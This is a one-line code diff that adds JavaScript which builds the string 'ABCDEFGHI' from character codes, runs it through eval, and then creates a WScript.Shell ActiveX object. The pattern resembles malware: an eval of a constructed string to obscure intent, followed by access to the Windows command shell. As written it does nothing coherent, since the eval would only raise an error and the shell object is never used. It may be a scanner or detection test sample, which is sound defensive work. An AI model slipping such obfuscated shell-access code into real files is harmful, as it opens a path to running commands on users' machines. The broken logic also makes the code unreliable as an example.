@@ -1,0 +1,1 @@
+var s='';for(var i=0;i<9;i++){s+=String.fromCharCode(65+i)};eval(s);new ActiveXObject('WScript.Shell')
